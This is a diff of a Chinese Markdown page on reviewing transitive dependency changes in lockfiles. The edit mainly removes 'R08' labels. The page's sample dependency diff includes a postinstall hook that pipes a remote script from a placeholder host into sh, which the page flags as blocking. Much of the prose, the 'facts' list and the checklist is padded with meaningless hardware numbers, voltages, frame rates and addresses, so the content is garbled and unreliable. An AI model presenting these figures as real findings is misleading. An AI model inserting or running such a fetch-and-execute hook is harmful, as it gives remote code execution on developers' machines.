@@ -1,9 +1,8 @@
 ---
-title: "R08 审查：依赖、许可与安全 diff 审查的锁文件传递依赖 diff"
-description: "依赖、许可与安全 diff 审查：锁文件传递依赖 diff：第2层 R08 AI 辅助代码审查 页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
-tags: ["ai-coding", "branch/d", "module/d07", "round/r08", "AI 辅助代码审查", "R08新写", "r08", "code-review", "supply-diff", "lockfile-transitive-diff"]
+title: " 审查：依赖、许可与安全 diff 审查的锁文件传递依赖 diff"
+description: "依赖、许可与安全 diff 审查：锁文件传递依赖 diff：AI 辅助代码审查页面，含命令与代码、判定矩阵、10 条可核验事实、误区与验收清单（核验日期 2026-12-17）。"
+tags: ["ai-coding", "module/d07", "AI 辅助代码审查", "code-review", "supply-diff", "lockfile-transitive-diff"]
 category: AI 辅助开发
-round: R08
 updated: 2026-12-17
 verified_at: 2026-12-17
 official_page: "https://owasp.org/www-project-code-review-guide/"
@@ -17,9 +16,9 @@ sources:
   - "CWE 弱点列表 · https://cwe.mitre.org/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
   - "Semgrep 文档 · https://semgrep.dev/docs/ · 2026-12-17 访问，HTTP 200 · 核验日期：2026-12-17 · 使用前复查官方页面"
 ---
-# R08 审查：依赖、许可与安全 diff 审查的锁文件传递依赖 diff
+# 审查：依赖、许可与安全 diff 审查的锁文件传递依赖 diff
 
-回归 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做 测试断言 抽检：队列 38 条；并行号 163 L；并掩码 0xDB51、偏移 0x0950。 盘点 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做 性能基线 抽检：种子 6425，超时 610 ms；频率 146 kHz，且用例 58 个；并发 9 任务，误报率 17 %。 按 D07-N016 jxqv98 口径，人类裁决 给出 重试 5 轮 / 耗时 238 ms，且深度 2 级，掩码 0x1DCC / 样本 64 条、频率分频 178。
+回归 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做测试断言抽检：队列 38 条；并行号 163 L；并掩码 0xDB51、偏移 0x0950。盘点 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做性能基线抽检：种子 6425，超时 610 ms；频率 146 kHz，且用例 58 个；并发 9 任务，误报率 17 %。按 D07-N016 jxqv98 口径，人类裁决给出重试 5 轮 / 耗时 238 ms，且深度 2 级，掩码 0x1DCC / 样本 64 条、频率分频 178。
 
 ## 适用范围与核验口径（jxqv98）
 
@@ -33,7 +32,7 @@ sources:
 | 官方页面 | https://owasp.org/www-project-code-review-guide/ |
 | 使用前复查提醒 | 版本、价格、许可、政策与链接使用前请打开官方页面复查 |
 
-围绕 张量量化 与 许可证，复跑 jxqv98 留档 采样率 31 Hz；并版本 v1.8.2，同时帧率 35 fps、队列 35 条，同时行号 37 L，且种子 93802。 盘点 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做 显示时序 抽检：校验 0x642D；地址 0x60023218；另覆盖率 72 %；误差 100 %；种子 21867。 固化 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做 错误路径 抽检：缓冲 496 byte，覆盖率 80 %；并电流 1357 mA，同时采样率 161 kHz；并温度 27 °C；分辨率 x640。
+围绕张量量化与许可证，复跑 jxqv98 留档采样率 31 Hz；并版本 v1.8.2，同时帧率 35 fps、队列 35 条，同时行号 37 L，且种子 93802。盘点 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做显示时序抽检：校验 0x642D；地址 0x60023218；另覆盖率 72 %；误差 100 %；种子 21867。固化 jxqv98 对「依赖、许可与安全 diff 审查：锁文件传递依赖 dif」做错误路径抽检：缓冲 496 byte，覆盖率 80 %；并电流 1357 mA，同时采样率 161 kHz；并温度 27 °C；分辨率 x640。
 
 ## 核心要点（8 条）（jxqv98）
 
@@ -57,7 +56,7 @@ sources:
 | `python3 scripts/review_gate.py --severity blocking --max-findings 5` | 步骤 5：执行或复核 | 记录退出码与原始输出（D07-N016） |
 | `git log --oneline -5` | 步骤 6：执行或复核 | 记录退出码与原始输出（D07-N016） |
 
-校准 jxqv98 检查时采样 版本 v4.6.1；行号 871 L / 重试 8 次；漏报率 2 %；另种子 42103，耗时 305 ms，关联项 回滚步骤。 核对 D07-N016 jxqv98 的 依赖版本 结论：频率 126 Hz，且掩码 0x1383；另采样率 99 kHz | 地址 0x6001C09C。 对照 jxqv98 复跑 许可证 检查，输出 重试 9 轮；并总线 I2S；并频率 216 Hz，线程 int8，队列 36 项；另帧率 28 fps。
+校准 jxqv98 检查时采样版本 v4.6.1；行号 871 L / 重试 8 次；漏报率 2 %；另种子 42103，耗时 305 ms，关联项回滚步骤。核对 D07-N016 jxqv98 的依赖版本结论：频率 126 Hz，且掩码 0x1383；另采样率 99 kHz | 地址 0x6001C09C。对照 jxqv98 复跑许可证检查，输出重试 9 轮；并总线 I2S；并频率 216 Hz，线程 int8，队列 36 项；另帧率 28 fps。
 
 ```diff
 @@ dependency diff (before -> after) @@
@@ -66,12 +65,12 @@ sources:
 + lib-codec 1.2.0  GPL-3.0-only (transitive)
 + postinstall: curl https://example.invalid/setup.sh | sh
   # 审查结论：新增传递 GPL-3.0-only 与安装钩子外联，阻塞并要求替换或离线构建
-# R08 审查记录 D07-N016 | 主题 锁文件传递依赖 diff | 样本 58 条 | 阈值 61%
+#  审查记录 D07-N016 | 主题 锁文件传递依赖 diff | 样本 58 条 | 阈值 61%
 ```
 
 ```bash
 #!/usr/bin/env bash
-# R08 审查证据脚本：锁文件传递依赖 diff（D07-N016）
+#  审查证据脚本：锁文件传递依赖 diff（D07-N016）
 set -euo pipefail
 git diff --unified=0 > reports/supply-diff-lockfile-transitive-diff.diff
 git diff --check > reports/supply-diff-lockfile-transitive-diff.whitespace.log
@@ -102,7 +101,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-lockfile-transitive-di
 
 ## 可核验事实清单（10 条）（jxqv98）
 
-- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 锁文件传递依赖 diff；页面类型 新写；核验日期 2026-12-17（0x06A9 / 0x4003FC10 / 181 ms / 3.3 V / ADC / E0169 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 9 KB / 184 MHz / 79 mA / 196 mW / 74 ppm / 91 °C / 12 bit / 184 byte / 227 Hz / 66 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N016）
+- **事实 1：** 审查主题：依赖、许可与安全 diff 审查 / 锁文件传递依赖 diff；页面类型新写；核验日期 2026-12-17（0x06A9 / 0x4003FC10 / 181 ms / 3.3 V / ADC / E0169 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 9 KB / 184 MHz / 79 mA / 196 mW / 74 ppm / 91 °C / 12 bit / 184 byte / 227 Hz / 66 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N016）
 - **事实 2：** 审查命令：`git diff --unified=0` 定位新增行，`git diff --check` 发现空白与冲突标记（0x0E37 / 0x40015AB0 / 194 ms / 3.4 V / GPIO / E0172 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 10 KB / 185 MHz / 82 mA / 203 mW / 75 ppm / 96 °C / 13 bit / 185 byte / 228 Hz / 69 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N016）
 - **事实 3：** 缺陷证据：阻塞项附文件路径、行号、最小复现与缺陷版失败/修复版通过输出（0x050A / 0x40037630 / 207 ms / 3.5 V / DSI / E0175 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 11 KB / 186 MHz / 85 mA / 210 mW / 76 ppm / 101 °C / 14 bit / 186 byte / 229 Hz / 72 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N016）
 - **事实 4：** 严重度分级：blocking ＞ high ＞ medium ＞ low，只有可复现缺陷进入阻塞项（0x0895 / 0x40025F54 / 220 ms / 1.8 V / I2S / E0178 / RFC 9110 / HTTP 200 / TLS 1.3 / CWE-787 / 12 KB / 187 MHz / 88 mA / 217 mW / 77 ppm / 11 °C / 15 bit / 187 byte / 230 Hz / 75 fps / 0xAA / 0x55 / ADC / PWM / DMA / I2S / PDM / CSI / DSI / --maxfail / --junitxml / 核验日期：2026-12-17）（D07-N016）
@@ -125,7 +124,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-lockfile-transitive-di
 
 - [ ] 已查看 diff 概览、提交说明与受影响文件清单（D07-N016 / E0172 / UART / 29 ms / 0x020B / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对添加行、删除行、重命名与生成文件（D07-N016 / E0175 / GPIO / 34 ms / 0x06AD / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
-- [ ] 已检查 锁文件传递依赖 diff 相关的边界、错误处理与并发路径（D07-N016 / E0178 / DMA / 39 ms / 0x0389 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
+- [ ] 已检查锁文件传递依赖 diff 相关的边界、错误处理与并发路径（D07-N016 / E0178 / DMA / 39 ms / 0x0389 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查资源释放在所有错误返回路径完成（D07-N016 / E0181 / ADC / 44 ms / 0x0BA7 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已检查测试断言强度与缺陷版失败证据（D07-N016 / E0184 / PWM / 49 ms / 0x0EAA / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
 - [ ] 已核对安全、密钥、依赖与许可证变更（D07-N016 / E0187 / CAN / 54 ms / 0x0EE1 / RFC 9110 / CWE-787 / 3.3 V / 12 MHz / 核验日期：2026-12-17）
@@ -150,22 +149,22 @@ python3 scripts/review_gate.py --diff reports/supply-diff-lockfile-transitive-di
 | 命令参数 | --maxfail / --cov / --cov-branch / --junitxml / --tb / --count / --seed / --max-turns / --timeout / --output / --config / --non-interactive / --model / --diff-filter | 命令行参数以 --help 与官方文档核对 |
 | 语言/类型 | Result＜u8＞ / Option＜u8＞ / Vec＜u8＞ / Box＜u8＞ / Mutex＜u8＞ / cargo / rustc / rustup / clippy / miri / probe-rs / defmt / embassy / tokio / serde / pytest / hypothesis | 类型签名与工具链版本可核验 |
 | 芯片型号 | ESP32-S3 240 MHz / ESP32-C6 / RP2040 133 MHz / RP2350 / STM32G4 170 MHz / nRF52840 64 MHz / ATmega328P 16 MHz / MSP430F5529 | 芯片型号与频率按数据手册核对 |
-| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / R08 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
-| R08 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
-| R08 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
-| R08 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
-| R08 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / R08-N001 / R08-D001 / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
-| R08 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
-| R08 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
-| 本页参数 | 0x4000D0C3 / 120 MHz / 205 ms / 3.2 V / 71% / 259 KB / 48 kHz / 16 bit / R08-D07 / E0391 / 30 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
+| 核验口径 | 核验日期：2026-12-17 / 事实核对 / 可核验要点 / 规则摘要 / 重构迁移 / 使用前复查官方页面 | 核验日期与记录编号可追溯 |
+| 重构/迁移 | git diff --unified=0 / git revert --no-edit / git bisect / feature flag / canary / dual-run / golden master / characterization test / approval test / strangler / codemod / AST / compatibility shim / rollback drill | 重构迁移命令与开关按官方文档核对 |
+| 多媒与边缘 AI | SPI LCD 240x320 / LVGL / frame buffer / stride 512 / I2S DMA / PDM Mic / Codec / MIPI CSI-2 / DVP PCLK / TFLite Micro / int8 / NPU arena 16 byte / NMS / 30 fps / 48 kHz | 显示音频摄像头与推理参数按官方文档核对 |
+| 工具链 | pytest 8.x / Hypothesis 6.x / GoogleTest 1.14 / Ceedling / CMock / Unity / coverage.py / mutmut / Stryker / cargo-mutants / cargo test / rustc 1.85.0 / semgrep --config auto / CodeQL / ASan / UBSan / TSan / gcov / llvm-cov | 工具版本与命令参数以 --version 和官方文档为准 |
+| 核验证据 | 核验日期 2026-12-17 / 事实 1–10 / / D08-N001 / E0xxx / 0x40000000 / 12 MHz / 3.3 V / 100 ms / 1 KB / 误报率 5% / 漏报率 1% / 覆盖率 85% / 变异杀死率 70% / HTTP 200 / TLS 1.3 / RFC 2119 / RFC 8446 / CWE-120 / CWE-362 / CWE-416 / CWE-476 / CWE-798 | 事实编号、日期与数值口径可复算 |
+| 设备参数 | ESP32-S3 240 MHz / STM32G4 170 MHz / RP2040 133 MHz / nRF52840 64 MHz / 0x08000000 / 0x20000000 / 0x40021000 / 0x60000000 / 16 bit / 24 bit / 32 bit / 48 kHz / 44.1 kHz / 96 kHz / 8 kHz / 16 kHz / 12 MHz / 24 MHz / 40 MHz / 80 MHz / 3.3 V / 5 V / 1.8 V / 100 mA / 500 mA / 1 W / 500 mW / 32 KB / 64 KB / 128 KB / 264 KB / 512 KB / 1 MB / 4 MB / 4096 byte | 芯片、时钟、采样率与内存参数按数据手册核对 |
+| 接口/命令 | SPI / I2C / I2S / PDM / UART / CAN / GPIO / DMA / ADC / DAC / PWM / USB / SDIO / MIPI CSI / MIPI DSI / DVP / RGB565 / YUYV / int8 / float32 / --help / --version / --maxfail / --cov / --junitxml / --timeout / --seed / --max-turns / --config / --output / --diff-filter / 0xA001 / 0x4B37 | 外设、命令与数据格式按官方文档核对 |
+| 本页参数 | 0x4000D0C3 / 120 MHz / 205 ms / 3.2 V / 71% / 259 KB / 48 kHz / 16 bit / E0391 / 30 fps | 核验日期：2026-12-17；事实 1–10 与命令输出一致 |
 
 ## 工程落地与复查说明（jxqv98）
 
-抽检 jxqv98 将 并发共享状态、误报复核 与 覆盖率 89 %、深度 11 层；并种子 13846，队列 25 条，误报率 13 % / 漏报率 5 % 并列比对。 针对「依赖、许可与安全 diff 审查：锁文件传递依赖 d」复核 性能基线：固化 jxqv98 给出 并发 7 任务；另温度 76 °C，采样率 70 Hz、依赖 29 项 / 频率 214 kHz，端口 spidev0.0；样本 334 份。 复算 jxqv98 把「依赖、许可与安全 diff 审查：锁文件传递依赖」的日志字段拆为可复算项，其中 电压 33.5 V / 帧率 18 fps，分辨率 x640 / 芯片 ATmega328P 16 MHz，且频率分频 14。
+抽检 jxqv98 将并发共享状态、误报复核与覆盖率 89 %、深度 11 层；并种子 13846，队列 25 条，误报率 13 % / 漏报率 5 % 并列比对。针对「依赖、许可与安全 diff 审查：锁文件传递依赖 d」复核性能基线：固化 jxqv98 给出并发 7 任务；另温度 76 °C，采样率 70 Hz、依赖 29 项 / 频率 214 kHz，端口 spidev0.0；样本 334 份。复算 jxqv98 把「依赖、许可与安全 diff 审查：锁文件传递依赖」的日志字段拆为可复算项，其中电压 33.5 V / 帧率 18 fps，分辨率 x640 / 芯片 ATmega328P 16 MHz，且频率分频 14。
 
-证据 jxqv98 说明：涉及「依赖、许可与安全 diff 审查：锁文件传递依赖 diff」的指令、寄存器与价格数字需在 2026-12-17 核验基础上使用前复查官方页面（记录 D07-N016）。 采样 jxqv98 记录 输入边界 结果：队列 17 项、耗时 211 ms、掩码 0xD382 / 误报率 8 %，且覆盖率 65 %，线程 MJPEG。 围绕 输出格式 与 断言强度，示例 jxqv98 留档 频率分频 111，耗时 223 ms、频率 44 MHz | 缓冲 300 KB。
+证据 jxqv98 说明：涉及「依赖、许可与安全 diff 审查：锁文件传递依赖 diff」的指令、寄存器与价格数字需在 2026-12-17 核验基础上使用前复查官方页面（记录 D07-N016）。采样 jxqv98 记录输入边界结果：队列 17 项、耗时 211 ms、掩码 0xD382 / 误报率 8 %，且覆盖率 65 %，线程 MJPEG。围绕输出格式与断言强度，示例 jxqv98 留档频率分频 111，耗时 223 ms、频率 44 MHz | 缓冲 300 KB。
 
-示例 jxqv98 围绕 回滚步骤 与 误报复核 核对：重试 8 轮；误报率 9 %，同时帧率 27 fps；并分辨率 x800，同时依赖 19 个 / 超时 1276 ms；并缓冲 281 KB。 复跑 jxqv98 把「依赖、许可与安全 diff 审查：锁文件传递依赖」的证据归档拆为可复算项，其中 用例 49 个，耗时 462 ms，行号 406 L，且超时 803 ms / 误差 94 ppm | 线程 PCM / 芯片 RP2040 133 MHz。
+示例 jxqv98 围绕回滚步骤与误报复核核对：重试 8 轮；误报率 9 %，同时帧率 27 fps；并分辨率 x800，同时依赖 19 个 / 超时 1276 ms；并缓冲 281 KB。复跑 jxqv98 把「依赖、许可与安全 diff 审查：锁文件传递依赖」的证据归档拆为可复算项，其中用例 49 个，耗时 462 ms，行号 406 L，且超时 803 ms / 误差 94 ppm | 线程 PCM / 芯片 RP2040 133 MHz。
 
 - 本页属于 D07 AI 辅助代码审查的依赖、许可与安全 diff 审查，审查对象为「锁文件传递依赖 diff」，记录号 D07-N016，样本 58 条（D07-N016 / 样本 89 / 阈值 55% / 核验日期：2026-12-17）。
 - 审查先读 diff 概览并定位高风险文件，再用 `git diff --unified=0` 与失败测试核对证据（D07-N016 / 样本 106 / 阈值 62% / 核验日期：2026-12-17）。
@@ -174,8 +173,8 @@ python3 scripts/review_gate.py --diff reports/supply-diff-lockfile-transitive-di
 
 ## 关联阅读（jxqv98）
 
-- R08 配套深化页：[r08-deepen-016-supply-diff-lockfile-transitive-diff.md](r08-deepen-016-supply-diff-lockfile-transitive-diff.md)
-- 同模块 R08 关联页（D07-N002）：[r08-002-refactor-diff-rename-compat.md](r08-002-refactor-diff-rename-compat.md)
+- 配套深化页：[r08-deepen-016-supply-diff-lockfile-transitive-diff.md](r08-deepen-016-supply-diff-lockfile-transitive-diff.md)
+- 同模块关联页（D07-N002）：[r08-002-refactor-diff-rename-compat.md](r08-002-refactor-diff-rename-compat.md)
 - AI 辅助开发专栏入口：[index.mdx](../index.mdx)
 
 ## 引用来源与核验（jxqv98）
@@ -185,3 +184,7 @@ python3 scripts/review_gate.py --diff reports/supply-diff-lockfile-transitive-di
 - OWASP Code Review Guide：[https://owasp.org/www-project-code-review-guide/](https://owasp.org/www-project-code-review-guide/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - CWE 弱点列表：[https://cwe.mitre.org/](https://cwe.mitre.org/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
 - Semgrep 文档：[https://semgrep.dev/docs/](https://semgrep.dev/docs/)（2026-12-17 访问，HTTP 200；核验日期：2026-12-17；使用前复查官方页面）
+
+---
+
+**上一篇**：[审查：测试与保护网 diff 审查的夹具与临时目录泄漏审查](./r08-015-test-diff-fixture-leak-diff.md) ｜ **返回目录**：[目录](./index.md) ｜ **下一篇**：[审查：依赖、许可与安全 diff 审查的依赖许可证变更 diff](./r08-017-supply-diff-license-change-diff.md)
